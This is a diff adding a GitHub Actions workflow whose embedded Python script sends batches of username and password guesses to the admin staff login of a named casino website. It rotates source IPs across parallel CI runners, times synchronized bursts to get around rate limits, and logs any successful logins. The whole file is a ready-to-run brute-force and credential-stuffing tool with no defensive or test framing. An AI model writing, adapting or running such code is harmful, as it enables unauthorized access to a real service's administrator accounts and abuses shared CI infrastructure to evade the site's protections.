@@ -1,0 +1,137 @@
+name: warm-probe
+on:
+  workflow_dispatch:
+    inputs:
+      jobs:
+        description: JSON array of [tag, username, pw1, ...] or [tag, [[user,pw],...]] or [tag, "BURST", username, pw1, ...] or [tag,"BURST",[[u,pw],...]] or [tag,"SYNC",T_epoch,[[u,pw],...]] or [tag,"WARM",T_epoch,[[u,pw],...]]
+        required: true
+      gap:
+        description: seconds between sequential attempts in one job
+        default: '1.4'
+      runner:
+        description: runner label (e.g. macos-13, ubuntu-24.04, windows-2022)
+        required: true
+permissions:
+  contents: read
+jobs:
+  sp:
+    runs-on: ${{ inputs.runner }}
+    timeout-minutes: 8
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        item: ${{ fromJSON(inputs.jobs) }}
+    steps:
+      - name: run
+        shell: bash
+        env:
+          ITEM: ${{ toJSON(matrix.item) }}
+          GAP: ${{ inputs.gap }}
+          RUNNER_LABEL: ${{ inputs.runner }}
+        run: |
+          PY=python
+          command -v python3 >/dev/null 2>&1 && PY=python3
+          $PY - <<'PY'
+          import json, os, time, urllib.request, urllib.error, threading, sys, http.client
+          item = json.loads(os.environ["ITEM"])
+          tag = str(item[0])
+          mode = item[1] if isinstance(item[1], str) else ""
+          burst = mode in ("BURST", "SYNC", "WARM")
+          warm = (mode == "WARM")
+          sync_at = 0.0
+          if burst:
+              base = 2
+              if mode in ("SYNC", "WARM"):
+                  sync_at = float(item[2]); base = 3
+              if isinstance(item[base], list):
+                  picks = [[str(p[0]), str(p[1])] for p in item[base]]
+              else:
+                  picks = [[str(item[base]), str(x)] for x in item[base + 1:]]
+          elif isinstance(item[1], list):
+              picks = [[str(p[0]), str(p[1])] for p in item[1]]
+          else:
+              picks = [[str(item[1]), str(x)] for x in item[2:]]
+          try: gap = float(os.environ.get("GAP") or "1.4")
+          except Exception: gap = 1.4
+          UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          HOST = "hathor.casino"
+          ip = "?"
+          try:
+              ip = urllib.request.urlopen("https://api.ipify.org", timeout=15).read().decode().strip()
+          except Exception:
+              ip = "iperr"
+          print("SIP " + json.dumps({"tag": tag, "ip": ip, "n": len(picks), "burst": burst, "warm": warm, "runner": os.environ.get("RUNNER_LABEL",""), "t": round(time.time(), 3)}), flush=True)
+          HDRS = {"User-Agent": UA, "Accept": "application/json, text/plain, */*",
+                  "Accept-Language": "lt-LT,lt;q=0.9,en-US;q=0.8,en;q=0.7",
+                  "Content-Type": "application/json",
+                  "Referer": "https://hathor.casino/admin.html", "Origin": "https://hathor.casino"}
+          def one(i, user, pw, barrier=None):
+              if barrier is not None:
+                  try: barrier.wait(timeout=20)
+                  except Exception: pass
+              data = json.dumps({"username": user, "password": pw}).encode()
+              req = urllib.request.Request("https://hathor.casino/admin/staff/login", data=data, method="POST", headers=HDRS)
+              ts = time.time(); code = 0; txt = ""; hd = {}
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r:
+                      code = r.status; txt = r.read().decode("utf-8", "replace"); hd = {k.lower(): v for k, v in r.headers.items()}
+              except urllib.error.HTTPError as e:
+                  code = e.code; txt = e.read().decode("utf-8", "replace"); hd = {k.lower(): v for k, v in (e.headers or {}).items()}
+              except Exception as e:
+                  txt = "ERR " + str(e)[:150]
+              rec = {"tag": tag, "i": i, "u": user, "pw": pw, "code": code, "ms": int((time.time() - ts) * 1000),
+                     "t": round(ts, 3), "tend": round(time.time(), 3), "body": txt[:400], "ip": ip,
+                     "rl_limit": hd.get("ratelimit-limit", ""), "rl_rem": hd.get("ratelimit-remaining", ""),
+                     "rl_reset": hd.get("ratelimit-reset", ""), "rid": hd.get("x-railway-request-id", "")}
+              print("SRES " + json.dumps(rec, ensure_ascii=False), flush=True)
+              if code == 200:
+                  print("SHIT " + json.dumps({"tag": tag, "i": i, "u": user, "pw": pw, "body": txt}, ensure_ascii=False), flush=True)
+          def one_warm(i, user, pw, pre_at):
+              conn = None; tconn = 0.0
+              while time.time() < pre_at: time.sleep(min(0.002, max(0.0, pre_at - time.time())))
+              try:
+                  conn = http.client.HTTPSConnection(HOST, 443, timeout=20)
+                  conn.connect(); tconn = time.time()
+              except Exception:
+                  conn = None
+              while time.time() < sync_at: time.sleep(0.0004)
+              data = json.dumps({"username": user, "password": pw}).encode()
+              hdrs = dict(HDRS); hdrs["Connection"] = "close"
+              ts = time.time(); code = 0; txt = ""; hd = {}
+              for attempt in range(2):
+                  try:
+                      c = conn if (attempt == 0 and conn is not None) else http.client.HTTPSConnection(HOST, 443, timeout=20)
+                      c.request("POST", "/admin/staff/login", body=data, headers=hdrs)
+                      r = c.getresponse(); code = r.status; txt = r.read().decode("utf-8", "replace")
+                      hd = {k.lower(): v for k, v in r.getheaders()}
+                      break
+                  except Exception as e:
+                      txt = "ERR " + str(e)[:150]; conn = None
+              rec = {"tag": tag, "i": i, "u": user, "pw": pw, "code": code, "ms": int((time.time() - ts) * 1000),
+                     "t": round(ts, 3), "tend": round(time.time(), 3), "body": txt[:400], "ip": ip,
+                     "warm": bool(tconn), "tconn": round(tconn, 3) if tconn else 0,
+                     "rl_limit": hd.get("ratelimit-limit", ""), "rl_rem": hd.get("ratelimit-remaining", ""),
+                     "rl_reset": hd.get("ratelimit-reset", ""), "rid": hd.get("x-railway-request-id", "")}
+              print("SRES " + json.dumps(rec, ensure_ascii=False), flush=True)
+              if code == 200:
+                  print("SHIT " + json.dumps({"tag": tag, "i": i, "u": user, "pw": pw, "body": txt}, ensure_ascii=False), flush=True)
+          if warm:
+              pre_at = sync_at - 6.0
+              ths = [threading.Thread(target=one_warm, args=(i, u, p, pre_at)) for i, (u, p) in enumerate(picks)]
+              for t in ths: t.start()
+              for t in ths: t.join()
+          elif burst:
+              if sync_at > 0:
+                  while time.time() < sync_at - 0.03:
+                      time.sleep(min(0.02, max(0.0, sync_at - time.time())))
+              bar = threading.Barrier(len(picks))
+              ths = [threading.Thread(target=one, args=(i, u, p, bar)) for i, (u, p) in enumerate(picks)]
+              for t in ths: t.start()
+              for t in ths: t.join()
+          else:
+              for i, (user, pw) in enumerate(picks):
+                  if i: time.sleep(gap)
+                  one(i, user, pw)
+          print("SDONE " + json.dumps({"tag": tag, "ip": ip, "t": round(time.time(), 3)}), flush=True)
+          PY
